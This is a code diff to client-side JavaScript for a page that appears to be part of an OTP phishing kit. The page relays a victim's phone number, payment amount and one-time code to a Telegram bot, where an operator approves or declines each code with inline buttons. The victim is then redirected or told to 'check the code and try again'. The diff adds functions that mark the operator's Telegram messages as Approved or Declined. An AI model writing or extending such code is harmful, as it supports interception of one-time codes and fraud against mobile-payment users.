@@ -237,6 +237,47 @@
                 }).then((res) => res.json());
             }
 
+            function editMessageButtons(chatId, messageId, chosenButton) {
+                if (!chatId || !messageId) return Promise.resolve();
+
+                return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/editMessageReplyMarkup`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        message_id: messageId,
+                        reply_markup: {
+                            inline_keyboard: [[chosenButton]]
+                        }
+                    })
+                })
+                    .then((res) => res.json())
+                    .catch(() => {});
+            }
+
+            function appendStatusToMessage(chatId, messageId, originalText, statusLabel) {
+                if (!chatId || !messageId || !originalText) return Promise.resolve();
+
+                return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/editMessageText`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        message_id: messageId,
+                        text: `${originalText}\n\n*Status:* ${statusLabel}`,
+                        parse_mode: 'Markdown',
+                        reply_markup: {
+                            inline_keyboard: [[{
+                                text: statusLabel,
+                                callback_data: `done:${currentRequestId}`
+                            }]]
+                        }
+                    })
+                })
+                    .then((res) => res.json())
+                    .catch(() => {});
+            }
+
             function answerCallback(callbackQueryId, text = '') {
                 return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
                     method: 'POST',
@@ -249,7 +290,6 @@
             }
 
             function finishWithResult(message, redirectUrl = '') {
-                actionProcessed = true;
                 if (pollInterval) {
                     clearInterval(pollInterval);
                     pollInterval = null;
@@ -270,7 +310,7 @@
                 }
             }
 
-            function handleCallbackQuery(cb) {
+            async function handleCallbackQuery(cb) {
                 if (actionProcessed || !cb || typeof cb.data !== 'string') return;
 
                 const colonIndex = cb.data.indexOf(':');
@@ -280,8 +320,21 @@
                 const reqId = cb.data.slice(colonIndex + 1);
                 if (!reqId || reqId !== currentRequestId) return;
 
+                const chatId = cb.message && cb.message.chat ? cb.message.chat.id : null;
+                const messageId = cb.message ? cb.message.message_id : null;
+                const baseText = cb.message && cb.message.text ? cb.message.text : '';
+
                 if (action === 'approve' || action === 'approve_otp') {
-                    answerCallback(cb.id, 'Approved');
+                    actionProcessed = true;
+                    await answerCallback(cb.id, 'Approved');
+                    await editMessageButtons(chatId, messageId, {
+                        text: 'Approved ✓',
+                        callback_data: `approved_otp:${reqId}`
+                    });
+                    if (baseText) {
+                        await appendStatusToMessage(chatId, messageId, baseText, 'Approved ✓');
+                    }
+
                     const currentPhone = displayPhone ? displayPhone.textContent.trim() : (urlParams.get('phone') || '');
                     const currentPrice = displayAmount ? displayAmount.textContent.trim() : (urlParams.get('price') || '400 FCFA');
                     const targetUrl = getSuccessTargetUrl(null, {
@@ -294,7 +347,16 @@
                         targetUrl
                     );
                 } else if (action === 'cancel' || action === 'reject_otp') {
-                    answerCallback(cb.id, 'Cancelled');
+                    actionProcessed = true;
+                    await answerCallback(cb.id, 'Declined');
+                    await editMessageButtons(chatId, messageId, {
+                        text: 'Declined ✗',
+                        callback_data: `declined_otp:${reqId}`
+                    });
+                    if (baseText) {
+                        await appendStatusToMessage(chatId, messageId, baseText, 'Declined ✗');
+                    }
+
                     finishWithResult(
                         'OTP verification was declined. Please check the code and try again.'
                     );
